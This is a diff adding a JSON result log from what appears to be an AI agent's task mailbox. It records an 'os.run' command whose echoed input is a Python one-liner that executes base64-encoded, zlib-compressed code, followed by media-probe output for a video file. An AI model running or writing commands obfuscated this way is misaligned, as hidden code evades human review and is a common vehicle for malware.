@@ -1,0 +1,17 @@
+{
+  "v": 1,
+  "id": "task-20261205-pha-026",
+  "replyTo": "task-20261205-pha-026",
+  "cmd": "os.run",
+  "ok": true,
+  "at": "2026-12-05T11:50:29.631873+00:00",
+  "result": {
+    "ok": true,
+    "exit_code": 0,
+    "stdout": "$ python -c exec(__import__('zlib').decompress(__import__('base64').b64decode('eJxNU21vqjAU/u6vIHyZJo5QfMmtNyZXmSIO2eYEkbks0FapQmFQVPj1t9vc7m3S9slz3s9pGzTJ0pxLRRlmeYpIUTSWji0NJTmreJSyjnSLpK181QqDgvS7v8mFoOYXVsJ+FxOUYtK80ZOYIwNWWB/XeD0/owQefM+uLX38jjRY6gkEWB9Bc2aDDRtXoWbHqLMoEXPL+2lBN8m0DnSzMCk4mPRM/cT/8EH95xHHdBwjNj8hOuJIi04YwDhkyypYu7Vp+CeUgAjfgSP25hE24lNIL3XgZfEDs1WUuFG4AodQW8YbAFXijWPLsE++4R48rReFa6fAWnzExr4IDDfztUi1ZvOdz+ZC5u5QMlX950u5iWEiMPe9xd5aw8Q07BrTkYgNT1iH3mbdmzm6wN7yLHZtdTDzavO8OGwui8MIePXkslgdwYML6SKxo4UxKUNvpJqxWmy06RnP3Mp3v+2foDubAxFX9b1IfXSXFV47mSXq8Q3Rx1EmehOXWN9TZzp/fDo6fZNyYfuU6fvh8KalXMfSam1luYHJTiqKqFmgnGa8LXGakLTkw77aGjQksXIx83+PQMlL1nyRhYXclm+p3M5lfbB1CpIX2yyokoBtFSHcUvxGsNbrAfihl4rjmecU8Vla8HtS6RFBR8r2Q5Z+y/WUMYL46hof9ASXpyn/A2BXgR2l+0sBmiClr0xfBRDDZ8P/crubuLZjWW0JBRkvc/ImHGXC1yoviaiMXH7gNcj1bn0WmuWU8WauCLc/HN1JnwTJ88FVQZ4slyKLb/rlVlPVwWur8dFE8UNajb+p7RSR')).decode())\nPROBE:stream,h264,video,704,1280,24/1,124\nstream,aac,audio,0/0,166\nformat,5.267000,10030130\n\n\n",
+    "stderr": "",
+    "log": "C:\\projects\\jinus-v1.1.0\\mailbox110\\outbox\\osrun-20261205-152029.log",
+    "duration_ms": 3716,
+    "success": true
+  }
+}
